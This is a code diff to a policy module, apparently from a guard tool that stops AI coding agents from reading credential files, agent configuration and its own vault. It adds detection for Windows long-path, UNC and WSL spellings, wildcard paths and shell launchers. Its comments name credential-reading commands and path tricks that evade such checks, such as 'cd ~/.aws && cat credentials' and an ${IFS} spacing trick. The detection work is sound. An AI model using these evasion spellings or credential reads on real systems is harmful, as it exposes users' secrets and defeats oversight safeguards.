@@ -32,7 +32,7 @@ const { znCommand, cliName } = require('../zn-command');
 // command wrapping). Bump it when a rule changes; see CONTRIBUTING.md.
 const shellVars = require('../shell-vars');
 const { normalizeWin32Spelling } = require('../win-path');
-const POLICY_RULES_VERSION = '2026-12-15.2';
+const POLICY_RULES_VERSION = '2026-12-19.1';
 
 /* ------------------------------ paths ------------------------------ */
 
@@ -69,6 +69,23 @@ function expandHome(p, home) {
 
 function slash(p) {
   return String(p).replace(/\\/g, '/');
+}
+
+// Windows long-path and device-path forms name the same file as the plain path: \\?\C:\x and \\.\C:\x are C:\x, and
+// \\?\UNC\host\share\x is \\host\share\x (also when written with "/"). On win32 they are read as the plain path before
+// a path is classified, so each form gets the verdict of the plain path. Other device paths are left as written.
+// The NT object-manager prefix \??\ is read the same way: \??\C:\x is C:\x and \??\UNC\host\share\x is \\host\share\x.
+const LONG_UNC_RE = /^([\\/])(?:[\\/][?.]|\?\?)[\\/]unc(?=[\\/])/i;
+const LONG_DRIVE_RE = /^(?:[\\/]{2}[?.]|[\\/]\?\?)[\\/](?=[A-Za-z]:)/;
+// A shell reading of an unquoted \\?\, \\.\ or \??\ takes the first backslash as an escape and keeps \?\, \.\ or ??\: read
+// the same way. A "?" cannot be part of a Windows name, nor a ":" after a "." folder, so no real file is read differently.
+const SHORT_UNC_RE = /^(?:[\\/]\?|\?\?)[\\/]unc(?=[\\/])/i;
+const SHORT_DRIVE_RE = /^(?:[\\/][?.]|\?\?)[\\/](?=[A-Za-z]:)/;
+function plainLongPath(p) {
+  if (process.platform !== 'win32' || typeof p !== 'string') return p;
+  if (LONG_UNC_RE.test(p)) return p.replace(LONG_UNC_RE, '$1');
+  if (SHORT_UNC_RE.test(p)) return p.replace(SHORT_UNC_RE, '\\');
+  return p.replace(LONG_DRIVE_RE, '').replace(SHORT_DRIVE_RE, '');
 }
 
 const DOTENV_BASENAME_RE = /^\.env(\.[A-Za-z0-9_.-]+)?$/;
@@ -173,6 +190,8 @@ const AGENT_CONFIG_RES = [
   [/(^|\/)\.agents\/hooks\.json$/, 'Antigravity hooks'],
   [/(^|\/)\.gemini\/config\/hooks\.json$/, 'Antigravity hooks'],
   [/(^|\/)\.gemini\/antigravity-cli\/settings\.json$/, 'Antigravity settings and permissions'],
+  [/(^|\/)\.agents\/mcp_config\.json$/, 'Antigravity MCP servers'],
+  [/(^|\/)\.gemini\/(config|antigravity)\/mcp_config\.json$/, 'Antigravity MCP servers'],
   [/(^|\/)\.github\/hooks\/[^/]*\.json$/, 'GitHub Copilot hooks'],
   [/(^|\/)\.github\/copilot\/settings(\.local)?\.json$/, 'GitHub Copilot settings'],
   [/(^|\/)\.copilot\/(hooks\/[^/]*|settings(\.local)?\.json|config\.json)$/, 'GitHub Copilot hooks and settings'],
@@ -421,8 +440,9 @@ function contextOf(opts = {}) {
  * Classify a resolved absolute path. `ctx` comes from contextOf.
  */
 /* The protected class of a path relative to a home folder (.zn, the plugin folders and the plugin state), or null. */
-function homeRelClass(rel) {
-  const r = String(rel).replace(/^(?:\.\/)+/, '').replace(/\/+$/, '');
+function homeRelClass(rel, fold) {
+  const r0 = String(rel).replace(/^(?:\.\/)+/, '').replace(/\/+$/, '');
+  const r = fold ? r0.toLowerCase() : r0;
   if (ci(/^\.zn(\/|$)/).test(r)) return { kind: 'zn_state', reason: 'zn keeps its vault and audit log in ~/.zn' };
   for (const [re, reason] of HOME_PLUGIN_RES) if (ci(re).test(r)) return { kind: 'agent_config', reason };
   return null;
@@ -465,14 +485,16 @@ function protectedElsewhere(text, opts) {
 }
 
 /* A relative name that, after a cd in the same command, is a credential file (cd ~/.aws && cat credentials, cd ~/.ssh && cat id_r*).
-   Each folder the cd may lead to is tried; a cd zn cannot follow (cd $DIR, cd -) may lead to any credential folder of the home
-   folder, so the name is tried there too. Returns { cls, viaUnknown, deny } (the credential class, whether only the cd zn cannot follow led to it,
-   and for a key file the refusal worked out at the folder the cd leads to) or null. */
+   Each folder the cd may lead to is tried; a cd zn cannot follow (cd $DIR, cd -) may lead to the home folder or any credential
+   folder of it, so the name is tried there too. Returns { cls, viaUnknown, deny } (the class, whether only the cd zn cannot follow
+   led to it, and for a key file the refusal worked out at the folder the cd leads to) or null. */
 // What a relative name read after a cd may be: a credential file, the zn state folder or a private key file (a .env file has its own check).
 const CD_READ_KINDS = new Set(['credential', 'zn_state', 'keyfile']);
 // The files zn keeps in its own folder, as named when a cd zn cannot follow may lead there.
 const ZN_STATE_NAME_RE = /^(?:\.\/)*(?:config\.(?:json|toml)|vault[^/]*|identity\.age|audit[^/]*|keychain[^/]*|key_scope[^/]*|config-approval[^/]*)$/i;
 const CRED_HOME_DIRS = ['.aws', '.ssh', '.docker', '.kube', '.config/gh', '.config/gcloud', '.azure'];
+// The registry token files kept in the home folder itself, as named when a cd zn cannot follow may lead there.
+const HOME_TOKEN_NAME_RE = /^(?:\.\/)*\.(?:npmrc|pypirc)$/i;
 function credentialAfterCd(text, opts) {
   const bases = opts.cdBases;
   const t = slash(text);
@@ -499,10 +521,11 @@ function credentialAfterCd(text, opts) {
     }
     return { cls: c, viaUnknown: false };
   }
-  // A cd zn cannot follow (cd $DIR, cd "$(dirname ...)") may lead into any credential folder of the home folder or the folder of a
-  // file a credential environment variable names, so the name is judged there too, a bare config or config.json included.
+  // A cd zn cannot follow (cd $DIR, cd "$(dirname ...)") may lead into any credential folder of the home folder, to the home folder
+  // itself (.npmrc, .pypirc) or into the folder of a file a credential environment variable names, so the name is judged there too,
+  // a bare config or config.json included.
   if (!bases.unknown) return null;
-  // The same cd may also lead to the home folder (.zn/config.json) or to zn's own folder (config.json, vault.age).
+  // The same cd may also lead to zn's own folder (config.json, vault.age), or to the home folder (.zn/config.json, .npmrc).
   const own = homeRelClass(t);
   if (own && own.kind === 'zn_state') return { cls: own, viaUnknown: true };
   if (ZN_STATE_NAME_RE.test(t)) {
@@ -515,6 +538,7 @@ function credentialAfterCd(text, opts) {
     }
   }
   const guesses = CRED_HOME_DIRS.map((d) => path.join(home, d));
+  if (HOME_TOKEN_NAME_RE.test(t)) guesses.push(home);
   const creds = contextOf(opts).creds;
   for (const f of creds.files) guesses.push(path.dirname(f));
   for (const d of creds.dirs) guesses.push(d);
@@ -533,7 +557,7 @@ function wordsAfterCd(readings) {
     for (const x of words) {
       if (seen && typeof x.text === 'string') keys.add(x.seq + ':' + x.text);
       const word = String(x.text).replace(/^[({]+/, '').toLowerCase();
-      if (CD_CMDS.has(word) || word === 'popd') seen = true;
+      if (CD_CMDS.has(word) || word === 'popd' || word === 'pop-location') seen = true;
       else if (/^(?:env|git)$/i.test(bareHead(x.head)) && /^(?:-C|--chdir(?:=.*)?)$/.test(String(x.text))) seen = true;
     }
   }
@@ -555,14 +579,62 @@ function cdCredentialOperand(w, text, afterCdKeys) {
   return cdReadCmds.has(head) || (w.git && /^(?:show|cat-file|diff|log|grep|blame|apply|archive)$/.test(String(w.sub || '')));
 }
 
+// The agent configuration folders (and ~/.config) of a home, as agentContext lists them, relative to that home.
+const WSL_AGENT_DIR_RE = /^(?:\.claude|\.codex|\.cursor|\.opencode|\.config(?:\/opencode)?)$/i;
+const WSL_AGENT_FILE_RE = /^(?:\.claude|\.codex|\.cursor|\.opencode|\.config\/opencode)\/[^/]+$/i;
+// On Windows a shell reading of an unquoted \\wsl$\..., \\wsl.localhost\... or \\localhost\c$\... takes the first
+// backslash as an escape, and the rest (\wsl$\..., \localhost\c$\...) resolves on the current drive. That resolution
+// (<drive>:/wsl$/..., <drive>:/localhost/c$/...) names the same place as the share, and the administrative share of a
+// drive on this machine (//localhost/c$, //127.0.0.1/c$) names the drive itself, so both are read as the path they lead to.
+// This machine is any name that reaches it without the network: localhost, any 127.x.y.z address, its own name
+// (os.hostname() or COMPUTERNAME, in any case) and ::1 in the form Windows uses for an IPv6 address in a UNC path (":"
+// written as "-", an optional zone "%n" written as "sn", then ".ipv6-literal.net"). A share on another machine is left
+// as written.
+const DRIVE_WSL_SHARE_RE = /^[a-z]:\/(wsl(?:\$|\.localhost)\/)/i;
+const ADMIN_SHARE_KEY_RE = /^(?:\/\/|[a-z]:\/)([^/]+)\/([a-z])\$(?=\/|$)/i;
+const LOOPBACK_V4_RE = /^127(?:\.\d{1,3}){3}$/;
+const IPV6_LITERAL_RE = /^([0-9a-f-]+)(?:s[0-9a-z]+)?\.ipv6-literal\.net$/i;
+function loopbackV6(a) {
+  try { return new URL('http://[' + a + ']/').hostname === '[::1]'; } catch (_) { return false; }
+}
+function thisMachine(host, env) {
+  const h = host.toLowerCase();
+  if (h === 'localhost' || LOOPBACK_V4_RE.test(h)) return true;
+  const v6 = IPV6_LITERAL_RE.exec(h);
+  if (v6) return loopbackV6(v6[1].replace(/-/g, ':'));
+  let own = '';
+  try { own = os.hostname(); } catch (_) { own = ''; }
+  return [own, (env || {}).COMPUTERNAME].some((n) => typeof n === 'string' && n !== '' && n.toLowerCase() === h);
+}
+function shareKeyOf(s, env) {
+  if (process.platform !== 'win32') return s;
+  const a = ADMIN_SHARE_KEY_RE.exec(s);
+  if (a && thisMachine(a[1], env)) return a[2] + ':' + (s.length === a[0].length ? '/' : s.slice(a[0].length));
+  return s.replace(DRIVE_WSL_SHARE_RE, '//$1');
+}
+
 function classifyResolved(abs, ctx) {
   const { home, creds, agent } = ctx;
-  const s = keyOf(slash(abs));
+  const s = shareKeyOf(keyOf(slash(plainLongPath(abs))), ctx.env);
   const h = keyOf(slash(path.resolve(home)));
-  const homes = agent.homes || [h];
+  // A Windows home seen from WSL (/mnt/c/Users/<name>) or a WSL home seen from Windows (\\wsl$\<distro>\home\<name>) is a
+  // home too: its .zn, agent settings, plugins and registry tokens are protected.
+  const wslHome = /^(?:\/mnt\/[a-z]\/users\/[^/]+|\/\/wsl(?:\$|\.localhost)\/[^/]+\/(?:home\/[^/]+|root))(?=\/|$)/i.exec(s);
+  // On Windows a POSIX home typed for a WSL shell (wsl -e cat /home/u/.zn/x, /mnt/c/Users/u/.zn) resolves to
+  // <drive>:/home/u or <drive>:/mnt/c/Users/u: also a home.
+  const wslPosix = process.platform === 'win32' ? /^[a-z]:\/(?:home\/[^/]+|root|mnt\/[a-z]\/users\/[^/]+)(?=\/|$)/i.exec(s) : null;
+  const otherHomes = [wslHome, wslPosix].filter(Boolean).map((m) => m[0]);
+  // A Windows drive mounted in WSL (/mnt/c) ignores case like Windows, also when the hooks run on Linux: below such a
+  // home, names are compared without regard to case (.ZN, .NPMRC and .Claude name .zn, .npmrc and .claude).
+  const mntHome = !!wslHome && wslHome[0][0] === '/';
+  const fold = (x) => (mntHome ? x.toLowerCase() : x);
+  const cis = (re) => (mntHome && !re.flags.includes('i') ? new RegExp(re.source, re.flags + 'i') : ci(re));
+  const fs0 = fold(s);
+  const homes = (agent.homes || [h]).concat(otherHomes);
   for (const h of homes) {
     const prefix = h.endsWith('/') ? h : h + '/';          // a home of "/" is its own prefix
-    if (s === prefix + '.zn' || s.startsWith(prefix + '.zn/')) return { kind: 'zn_state', reason: 'zn keeps its vault and audit log in ~/.zn' };
+    const fp = fold(prefix);
+    if (fs0 === fp + '.zn' || fs0.startsWith(fp + '.zn/')) return { kind: 'zn_state', reason: 'zn keeps its vault and audit log in ~/.zn' };
   }
   // A ZN_HOME that moves zn's folder elsewhere. A value that is a home folder or a drive root is not taken: it would
   // protect the whole home folder.
@@ -578,11 +650,12 @@ function classifyResolved(abs, ctx) {
     const wide = zh === '' || zh === fsRoot || homes.some(sameHome);
     if (!wide && (s === zh || s.startsWith(zh + '/'))) return { kind: 'zn_state', reason: 'zn keeps its vault and audit log in ZN_HOME' };
   }
-  for (const [re, reason] of AGENT_CONFIG_RES) if (ci(re).test(s)) return { kind: 'agent_config', reason };
+  for (const [re, reason] of AGENT_CONFIG_RES) if (cis(re).test(s)) return { kind: 'agent_config', reason };
   for (const h of homes) {
     const prefix = h.endsWith('/') ? h : h + '/';
-    if (!s.startsWith(prefix)) continue;
-    const c = homeRelClass(s.slice(prefix.length));
+    const fp = fold(prefix);
+    if (!fs0.startsWith(fp)) continue;
+    const c = homeRelClass(fs0.slice(fp.length), mntHome);
     if (c) return c;
   }
   // The directory itself (`cd ~/.claude`, `mv ~/.codex`, `rm -r ~/.cursor`) and the files directly in it.
@@ -590,19 +663,26 @@ function classifyResolved(abs, ctx) {
   if (agent.dirs.some((d) => s.startsWith(d + '/') && !s.slice(d.length + 1).includes('/'))) {
     return { kind: 'agent_config', reason: 'a file in an agent configuration directory' };
   }
+  // The agent configuration folders of such a home (agentContext builds them for the home folder only).
+  for (const x of otherHomes) {
+    if (!s.startsWith(x + '/')) continue;
+    const rel = s.slice(x.length + 1);
+    if (WSL_AGENT_DIR_RE.test(rel)) return { kind: 'agent_config', reason: 'an agent configuration directory' };
+    if (WSL_AGENT_FILE_RE.test(rel)) return { kind: 'agent_config', reason: 'a file in an agent configuration directory' };
+  }
   if (agent.files.has(s)) return { kind: 'agent_config', reason: 'the agent configuration file the environment names' };
   if ((agent.plugins || []).some((d) => s === d || s.startsWith(d + '/'))) return { kind: 'agent_config', reason: 'the agent plugins' };
   if (agent.state && agent.state.has(s)) return { kind: 'agent_config', reason: 'the agent configuration and plugin state' };
   if (platformCaseInsensitive() ? s.endsWith('.pub') : slash(abs).endsWith('.pub')) return null;
   if (creds.files.has(s)) return { kind: 'credential', reason: 'a file named by a credential environment variable' };
   for (const d of creds.dirs) if (s === d || s.startsWith(d + '/')) return { kind: 'credential', reason: 'a directory named by a credential environment variable' };
-  for (const [re, reason] of CREDENTIAL_RES) if (ci(re).test(s)) return { kind: 'credential', reason };
-  if (ci(GNUPG_DIR_RE).test(s)) return { kind: 'credential', reason: GNUPG_DIR_REASON };
-  if (s === h + '/.npmrc' || s === h + '/.pypirc') return { kind: 'credential', reason: 'package registry token' };
+  for (const [re, reason] of CREDENTIAL_RES) if (cis(re).test(s)) return { kind: 'credential', reason };
+  if (cis(GNUPG_DIR_RE).test(s)) return { kind: 'credential', reason: GNUPG_DIR_REASON };
+  if (homes.some((x) => fs0 === fold(x) + '/.npmrc' || fs0 === fold(x) + '/.pypirc')) return { kind: 'credential', reason: 'package registry token' };
   // With "\" a separator too, so a Windows spelling names the same file on every platform.
   const base = path.basename(s);
-  if (ci(DOTENV_BASENAME_RE).test(base) && !ci(DOTENV_SAFE_RE).test(base)) return { kind: 'dotenv', reason: '.env file' };
-  if (ci(SSH_KEY_BASENAME_RE).test(base)) return { kind: 'credential', reason: 'SSH private key' };
+  if (cis(DOTENV_BASENAME_RE).test(base) && !cis(DOTENV_SAFE_RE).test(base)) return { kind: 'dotenv', reason: '.env file' };
+  if (cis(SSH_KEY_BASENAME_RE).test(base)) return { kind: 'credential', reason: 'SSH private key' };
   if (KEY_CONTAINER_RE.test(base)) return { kind: 'credential', reason: 'key store, which holds private keys' };
   if (KEY_FILE_RE.test(base)) return { kind: 'keyfile', reason: 'a private key file' };
   return null;
@@ -612,8 +692,14 @@ function classifyResolved(abs, ctx) {
 // drive path it names. A device path that names no drive comes back unresolved and is refused. Only on win32.
 // opts.literal asks for the other reading: the text as a native tool opens it (/c/x/.env is C:\c\x\.env), not as Git Bash,
 // Cygwin or WSL map it. A tool path is judged under both readings (bothReadings); shell words get the mapped one first.
+// The long-path and NT object-manager forms (\\?\C:\x, \??\C:\x, \\?\UNC\host\share\x, \??\UNC\host\share\x) are first read as
+// the plain path (plainLongPath), so a share keeps the verdict of its plain \\host\share form and \??\UNC\localhost\c$\x is C:\x.
+// A device path that still names no drive (\\?\Volume{...}, \\.\PhysicalDrive0, \\?\GLOBALROOT\...) comes back unresolved and is
+// refused. Under opts.literal only plainLongPath applies: a native tool opens \\?\C:\x as C:\x too.
 function winSpelled(text, opts) {
-  return process.platform === 'win32' && !(opts && opts.literal) ? normalizeWin32Spelling(text) : { text, unresolved: false };
+  if (process.platform !== 'win32' || typeof text !== 'string') return { text, unresolved: false };
+  const plain = plainLongPath(text);
+  return opts && opts.literal ? { text: plain, unresolved: false } : normalizeWin32Spelling(plain);
 }
 
 /** Runs `check(opts)` under the mapped reading of `p`, then under the literal one when the two differ; the first refusal wins. */
@@ -977,6 +1063,14 @@ const GLOB_BRACKETS_MAX = 1000;
 // Most characters times brace alternatives a glob word may need to check.
 const GLOB_WORK_MAX = 2000000;
 
+// A device prefix (\\.\C:\) that a shell reading leaves as \.\C:\ names the drive path: a pattern is matched
+// against the drive path (a written-out path is classified by its names already).
+const SHORT_DEVICE_DRIVE_RE = /^[\\/]\.[\\/](?=[A-Za-z]:)/;
+function globPlainPath(p) {
+  const q = plainLongPath(p);
+  return process.platform === 'win32' && typeof q === 'string' ? q.replace(SHORT_DEVICE_DRIVE_RE, '') : q;
+}
+
 function globClass(word, opts = {}) {
   if (!GLOB_RE.test(word)) return null;
   let brackets = 0;
@@ -990,16 +1084,22 @@ function globClass(word, opts = {}) {
   // pattern is refused as too broad instead of being checked.
   if (alts.length * word.length > GLOB_WORK_MAX) return { kind: 'credential', reason: 'a pattern too broad to check' };
   let keyHit = null;
+  let agentHit = null;
   const examples = [...GLOB_EXAMPLES.map((e) => path.resolve(ctx.home, e)), ...PROJECT_EXAMPLES.map((e) => path.resolve(ctx.cwd, e))];
   for (const alt of alts) {
     const e = expandEnv(expandHome(alt, ctx.home), ctx.env);
     if (e.credentialVar) return { kind: 'credential', reason: 'a pattern built from $' + e.credentialVar };
     if (e.agentVar) return { kind: 'agent_config', reason: 'a pattern built from $' + e.agentVar };
-    const abs = slash(path.resolve(ctx.cwd, e.text));
+    const abs = slash(path.resolve(ctx.cwd, globPlainPath(e.text)));
     // Any pattern whose last name starts with .env names a .env file.
     if (!opts.skipDotenv && keyOf(path.posix.basename(abs)).startsWith('.env')) return { kind: 'credential', reason: 'a pattern that matches a .env file' };
-    const re = globRegExp(keyOf(abs));
+    // An administrative share of this machine is matched as its drive path.
+    const re = globRegExp(shareKeyOf(keyOf(abs), ctx.env));
     if (re.impossible) continue;
+    // Agent configuration may be read, so it does not stop the search for a credential the pattern also matches.
+    const anchored = globAnchorClass(abs, ctx, opts);
+    if (anchored && anchored.kind !== 'agent_config') return anchored;
+    if (anchored) agentHit = agentHit || anchored;
     for (const ex of examples) {
       const c = classifyResolved(ex, ctx);
       if (c && !(opts.skipDotenv && c.kind === 'dotenv') && re.test(keyOf(slash(ex)))) {
@@ -1019,7 +1119,86 @@ function globClass(word, opts = {}) {
       }
     }
   }
-  return keyHit;
+  return keyHit || agentHit;
+}
+
+// Folders (and files) the policy protects, relative to a home folder and to the project. A pattern whose leading names
+// match one of them through a wildcard in a folder name names a path inside it, so it is judged as that path, as if
+// written out, even when nothing is on the disk yet.
+const GLOB_ANCHOR_HOME = ['.zn', '.claude', '.codex', '.cursor', '.opencode', '.config', '.config/opencode', '.config/opencode/plugins',
+  '.config/opencode/plugin', '.opencode/plugins', '.opencode/plugin', '.agents', '.copilot', '.copilot/hooks', '.github', '.github/hooks',
+  '.github/copilot', '.gemini', '.gemini/config', '.gemini/antigravity-cli', '.zcode', '.zcode/cli', '.zcode/v2', '.gnupg',
+  'AppData/Roaming/gnupg', '.aws', '.ssh', '.docker', '.kube', '.config/gh', '.config/gcloud', '.azure', '.claude/plugins',
+  '.codex/plugins', '.cursor/plugins', '.zcode/cli/plugins', '.gemini/config/plugins', '.gemini/antigravity-cli/plugins'];
+const GLOB_ANCHOR_PROJECT = ['.claude', '.codex', '.cursor', '.cursor/rules', '.opencode', '.opencode/plugins', '.opencode/plugin', '.agents',
+  '.agents/plugins', '.github', '.github/hooks', '.github/copilot', '.gemini', '.copilot', '.copilot/hooks'];
+// Most nested folder names a pattern is followed through (each level fills in one more protected folder).
+const GLOB_ANCHOR_DEPTH = 4;
+const GLOB_ANCHORS = new WeakMap();
+function globAnchorsOf(ctx) {
+  let v = GLOB_ANCHORS.get(ctx);
+  if (v) return v;
+  // key -> whether the entry itself is protected (a file, or plugin state): a pattern may name it, not only a path inside it.
+  const out = new Map();
+  const add = (k, self = false) => {
+    if (!k) return;
+    const key = keyOf(String(k)).replace(/\/+$/, '');
+    out.set(key, out.get(key) || self);
+  };
+  const homes = (ctx.agent && ctx.agent.homes) || [keyOf(slash(path.resolve(ctx.home)))];
+  for (const h of homes) for (const r of GLOB_ANCHOR_HOME) add(h.replace(/\/+$/, '') + '/' + r);
+  for (const r of GLOB_ANCHOR_PROJECT) add(slash(path.resolve(ctx.cwd, r)));
+  if (ctx.agent) {
+    for (const d of ctx.agent.dirs) add(d);
+    for (const d of ctx.agent.roots) add(d);
+    for (const d of ctx.agent.plugins || []) add(d);
+    for (const f of ctx.agent.files || []) add(f, true);
+    for (const f of ctx.agent.state || []) add(f, true);
+  }
+  if (ctx.znHome) add(slash(ctx.znHome));
+  if (ctx.creds) {
+    for (const d of ctx.creds.dirs) add(d);
+    for (const f of ctx.creds.files) add(f, true);
+  }
+  v = [...out.keys()].filter((k) => k && !GLOB_RE.test(k)).map((k) => ({ key: k, segs: k.split('/'), self: out.get(k) }));
+  GLOB_ANCHORS.set(ctx, v);
+  return v;
+}
+
+/**
+ * The class of a protected path that a pattern names through a wildcard in one of its folder names, or null. The
+ * folder names the wildcard matches are filled in from the protected folders above, and the path is classified as if
+ * written out (a key file or a .env file is left to the checks that read their content).
+ */
+function globAnchorClass(abs, ctx, opts, depth = 0) {
+  // An administrative share of this machine is read as its drive, like classifyResolved does.
+  const key = shareKeyOf(keyOf(String(abs)), ctx.env);
+  if (depth > GLOB_ANCHOR_DEPTH || !GLOB_RE.test(key)) return null;
+  const segs = key.split('/');
+  // The names before the first wildcard must be the anchor's own names: only the rest is matched as a pattern.
+  let first = 0;
+  while (first < segs.length && !GLOB_RE.test(segs[first])) first++;
+  for (const a of globAnchorsOf(ctx)) {
+    // A folder counts only when the pattern goes on inside it: a project pattern such as * names the folders next to
+    // .claude as much as .claude itself, and listing them is allowed.
+    if (a.segs.length > segs.length || (a.segs.length === segs.length && !a.self)) continue;
+    if (a.segs.length <= first) continue;
+    let same = true;
+    for (let k = 0; k < first && same; k++) same = a.segs[k] === segs[k];
+    if (!same) continue;
+    const head = segs.slice(0, a.segs.length);
+    const re = globRegExp(head.join('/'));
+    if (re.impossible || !re.test(a.key)) continue;
+    // A bare * stands for every name in a folder (a shell leaves out the ones that start with a dot): it is not read
+    // as naming a dot folder here, the examples and the disk check judge it.
+    let bare = false;
+    for (let k = first; k < a.segs.length && !bare; k++) bare = a.segs[k].startsWith('.') && /^\*+$/.test(segs[k]);
+    if (bare) continue;
+    const filled = [a.key, ...segs.slice(a.segs.length)].join('/');
+    const c = globAnchorClass(filled, ctx, opts, depth + 1) || classifyResolved(filled, ctx);
+    if (c && c.kind !== 'keyfile' && c.kind !== 'dotenv') return c;
+  }
+  return null;
 }
 
 /**
@@ -1142,7 +1321,13 @@ function readHead(abs, max) {
 
 /* A .pem, .key or .p8 file: refused when it holds a private key, allowed when it is a certificate or a public key. */
 function keyFileDenial(p, c, opts) {
-  if (GLOB_RE.test(p)) return keyFileGlobDenial(p, c, opts);
+  if (GLOB_RE.test(p)) {
+    // A wildcard in a folder name can put the file inside a protected folder (a keyring, ~/.zn): judged as that path.
+    const g = globClass(p, opts);
+    if (g && g.kind === 'zn_state') return vaultMessage(opts);
+    if (g && g.kind === 'credential') return credentialDenial(p, g);
+    return keyFileGlobDenial(p, c, opts);
+  }
   const r = resolvedOrDeny(p, opts);
   if (r.deny) return r.deny;
   const text = readHead(r.abs, KEY_SCAN_BYTES);
@@ -1417,7 +1602,7 @@ function isInstructionPath(p, opts = {}) {
   const expanded = expandEnv(expandHome(p, ctx.home), ctx.env);
   // Windows drops trailing dots and spaces (and a stream suffix) from every name, so `AGENTS.md.` opens AGENTS.md:
   // the same normalization as classifyPath, on the text, so it also holds for a file that does not exist yet.
-  expanded.text = stripStreams(expanded.text);
+  expanded.text = stripStreams(plainLongPath(expanded.text));
   const abs = path.resolve(ctx.cwd, expanded.text);
   const candidates = new Set([abs, ...targetsOf(abs)]);
   const physical = physicalDotDot(expanded.text, ctx.cwd);
@@ -1664,6 +1849,12 @@ function instructionWriteInPatch(cmd, opts) {
 // Characters a backslash escapes in bash, outside and inside double quotes.
 const ESCAPABLE = /[\\"'`$ \t;&|()<>\n#*?[\]{}~]/;
 const DQ_ESCAPABLE = /["\\$`\n]/;
+// The wildcard and brace characters a backslash may stand before as a path separator (WIN_SEPARATOR_READING).
+const WILDCARD_AFTER_SEPARATOR = /[*?[\]{}~]/;
+// A reading of the command in which every backslash outside quotes that stands before a letter, a dot or a wildcard
+// character is a path separator, the way PowerShell and Windows programs read it. Passed as `posix`.
+const WIN_SEPARATOR_READING = 'win-separator';
+const WIN_SEPARATOR_BEFORE_WILDCARD_RE = /\\[*?[\]{}~]/;
 
 /**
  * Split a shell command into top-level words of its first simple command.
@@ -1676,6 +1867,8 @@ const DQ_ESCAPABLE = /["\\$`\n]/;
  *        unquoted, unescaped $ (an expansion the shell splits into words)
  */
 function scanFirstCommand(cmd, posix = false) {
+  const winSep = posix === WIN_SEPARATOR_READING;
+  if (winSep) posix = false;
   const s = String(cmd);
   const words = [];
   let i = 0;
@@ -1715,6 +1908,9 @@ function scanFirstCommand(cmd, posix = false) {
       // separator (C:\Users\me\.aws\credentials), and the escape would eat it.
       // bashDenial scans both readings (posix: every backslash escapes).
       if (!posix && !ESCAPABLE.test(s[i + 1])) { pushChar(ch, i); continue; }
+      // In the Windows separator reading, before a wildcard character too (C:\Users\me\*.txt, dir\[a]b.txt): PowerShell
+      // reads the backslash as the separator and still expands the wildcard.
+      if (winSep && WILDCARD_AFTER_SEPARATOR.test(s[i + 1])) { pushChar(ch, i); continue; }
       pushChar(s[i + 1], i);
       i++;
       continue;
@@ -1860,7 +2056,7 @@ const DOTENV_METADATA_CMDS = new Set(['touch', 'test', '[', '[[', 'rm', 'rmdir',
   'set-location', 'sl', 'write-output', 'write-host', 'join-path',
   // Commands that only print: they come up inside $( ) in a command that reads the file.
   'date', 'true', 'false', 'whoami', 'hostname', 'uname', 'id', 'basename', 'dirname', 'printf', 'seq', 'expr', 'realpath', 'readlink']);
-const SHELL_HEADS = new Set(['sh', 'bash', 'zsh', 'dash', 'ksh', 'fish', 'ash', 'powershell', 'pwsh', 'cmd']);
+const SHELL_HEADS = new Set(['sh', 'bash', 'zsh', 'dash', 'ksh', 'fish', 'ash', 'powershell', 'pwsh', 'pwsh-preview', 'cmd']);
 // Programs whose --env-file option only reads the file it names, and the dotenv runners whose -e / -f / --env-file option does.
 // Only the option's value counts as read; the program as a whole is judged as before (node -e can still write .env).
 const ENV_FILE_OPTION_PROGRAMS = new Set(['node', 'nodejs', 'bun', 'deno', 'docker', 'podman', 'docker-compose', 'podman-compose']);
@@ -2068,7 +2264,7 @@ function envFileValueWords(words, opts) {
   return out;
 }
 
-const AGENT_CONFIG_MENTION_RE = /\.claude\/settings|\.codex\/|\.cursor\/hooks|\.gemini\/config\/hooks|\.copilot\/(?:hooks|settings|config)|\.github\/hooks|\.github\/copilot\/settings|github-copilot\/policy\.d|\.gemini\/settings|gemini-cli\/settings|\.zcode\/(?:cli\/)?config|antigravity-cli\/settings|opencode\.jsonc?|\.opencode\/|\.config\/opencode\//i;
+const AGENT_CONFIG_MENTION_RE = /\.claude\/settings|\.codex\/|\.cursor\/hooks|\.gemini\/config\/hooks|\.copilot\/(?:hooks|settings|config)|\.github\/hooks|\.github\/copilot\/settings|github-copilot\/policy\.d|\.gemini\/settings|gemini-cli\/settings|\.zcode\/(?:cli\/)?config|antigravity-cli\/settings|\.gemini\/(?:config|antigravity)\/mcp_config|\.agents\/mcp_config|opencode\.jsonc?|\.opencode\/|\.config\/opencode\//i;
 // .agents is shared with other tools (Codex reads .agents/skills; Antigravity keeps rules and workflows there), so
 // only the folder itself, its hooks file, globs or ".." inside it, and changing into it count as touching the hook.
 // Written as three linear pieces (the one pattern it replaces retried the whole rest of a word at every `.agents/` in it):
@@ -2627,7 +2823,7 @@ function shellCodesOf(words, out = new Set()) {
 }
 
 // Shells, PowerShell and cmd: when a wrapper chain does not resolve, the first of these words followed by code still counts.
-const FALLBACK_LAUNCHERS = new Set([...SHELL_NAMES, 'busybox', 'pwsh', 'powershell', 'cmd', 'su', 'sg', 'runuser', 'script', 'flock']);
+const FALLBACK_LAUNCHERS = new Set([...SHELL_NAMES, 'busybox', 'pwsh', 'pwsh-preview', 'powershell', 'cmd', 'su', 'sg', 'runuser', 'script', 'flock']);
 // Options of bash and zsh that take a value, which may sit between the shell and -c.
 const SHELL_VALUE_OPTS = new Set(['-O', '+O', '-o', '+o', '--rcfile', '--init-file', '--init-command']);
 const FALLBACK_HEAVY_MAX = 16;
@@ -2663,7 +2859,7 @@ function launcherCodes(w, k, name, out) {
     // runuser -u user -- command goes on through the wrapper chain; the others are done.
     return name !== 'runuser';
   }
-  if (name === 'pwsh' || name === 'powershell') {
+  if (name === 'pwsh' || name === 'pwsh-preview' || name === 'powershell') {
     let first = -1;
     for (let j = k + 1; j < w.length; j++) {
       const t = w[j].text;
@@ -3338,10 +3534,30 @@ const PRINTF_V_RE = /(^|[\s;&|(){}])printf\s+-v\s+([A-Za-z_][A-Za-z0-9_]{0,63})\
 
 /* The command read as written, then with ${IFS}, $IFS and ${IFS:0:1} read as the spaces they stand for (tee${IFS}~/.zn/config.json). */
 function bashDenialOf(cmd, opts = {}) {
-  const found = bashDenialText(cmd, opts);
+  const found = bashDenialSpaces(cmd, opts);
   if (found || typeof cmd !== 'string' || !cmd.includes('IFS')) return found;
   const folded = require('../destructive').foldIfs(cmd);
-  return folded === cmd ? found : bashDenialText(folded, opts);
+  return folded === cmd ? found : bashDenialSpaces(folded, opts);
+}
+
